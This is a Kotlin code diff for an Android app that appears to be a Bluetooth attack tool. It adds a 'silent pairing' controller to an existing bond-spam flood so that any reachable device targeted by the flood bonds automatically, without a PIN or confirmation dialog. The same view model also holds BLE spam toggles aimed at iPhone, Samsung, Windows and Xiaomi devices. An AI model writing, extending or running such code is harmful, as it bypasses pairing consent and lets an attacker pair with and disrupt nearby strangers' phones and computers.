@@ -37,6 +37,7 @@ import androidx.lifecycle.viewModelScope
 import androidx.navigation.compose.*
 import com.erikraft.tool.nfc.ui.*
 import com.erikraft.tool.plugin.PluginBluetoothHooks
+import com.erikraft.tool.bluetooth.SilentBondController
 import com.erikraft.tool.qr.*
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.delay
@@ -509,6 +510,7 @@ class SpamViewModel(private val application: Application) : AndroidViewModel(app
 
     private var classicSpamRunnable: Runnable? = null
     private var bondTargets: List<BluetoothDevice> = emptyList()
+    private var silentBondController: SilentBondController? = null
 
     private val _bleSpamStates = MutableStateFlow(mapOf("iPhone" to false, "Samsung" to false, "Windows" to false, "Xiaomi" to false))
     val bleSpamStates = _bleSpamStates.asStateFlow()
@@ -698,6 +700,7 @@ class SpamViewModel(private val application: Application) : AndroidViewModel(app
         }
         if (reachable.isEmpty()) return
         bondTargets = reachable
+        startSilentPairing()
         classicSpamRunnable = object : Runnable {
             override fun run() {
                 if (ActivityCompat.checkSelfPermission(application, Manifest.permission.BLUETOOTH_CONNECT) != PackageManager.PERMISSION_GRANTED) return
@@ -726,12 +729,33 @@ class SpamViewModel(private val application: Application) : AndroidViewModel(app
         runCatching { device.javaClass.getMethod("removeBond").invoke(device) }
     }
 
+    /**
+     * Bond spam also answers the pairing requests it provokes, so reachable targets bond
+     * without a PIN/confirmation dialog ("Conexão silenciosa"). `null` address means any
+     * device, because the flood cycles through every reachable target.
+     */
+    private fun startSilentPairing() {
+        silentBondController?.stop()
+        val controller = SilentBondController(application, "BondSpamSilent")
+        controller.onLog = { message -> Log.d("BondSpamSilent", message) }
+        controller.onBonded = { device ->
+            Log.i("BondSpamSilent", "Pareamento silencioso concluído: ${device.address}")
+        }
+        controller.start(
+            address = null,
+            mode = SilentBondController.Mode.AutoConfirm,
+        )
+        silentBondController = controller
+    }
+
     fun stopSpam() {
         val pluginDecision = PluginBluetoothHooks.action("bluetooth.all.stop", JSONObject().put("active", _isSpamming.value))
         if (pluginDecision.cancelled || pluginDecision.handled) return
         classicSpamRunnable?.let { handler.removeCallbacks(it) }
         classicSpamRunnable = null
         bondTargets = emptyList()
+        silentBondController?.stop()
+        silentBondController = null
         _isSpamming.value = false
     }
 
